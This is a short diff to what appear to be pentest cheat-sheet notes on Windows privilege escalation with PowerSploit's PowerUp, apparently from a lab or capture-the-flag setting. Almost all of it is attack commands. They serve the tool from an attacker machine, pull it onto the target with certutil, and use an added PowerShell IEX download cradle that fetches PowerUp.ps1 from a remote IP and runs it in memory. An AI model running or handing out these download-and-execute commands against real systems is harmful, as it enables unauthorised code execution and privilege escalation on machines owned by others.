@@ -11,5 +11,8 @@
 * `git clone https://github.com/PowerShellMafia/PowerSploit`
 * `cd ~/PowerSploit/Privesc`
 * `python -m SimpleHTTPServer 80`
-* `certutil.exe -urlcache -split -f http://192.168.136.133/PowerUp.ps1 PowerUp.ps1`
+
+Download and run
+* Can download but not able to run: `certutil.exe -urlcache -split -f http://192.168.136.133/PowerUp.ps1 PowerUp.ps1`
+* `PS > IEX(New-Object Net.WebClient).downloadString('http://10.10.14.14/PowerUp.ps1')`
 * `.\PowerUp.ps1`
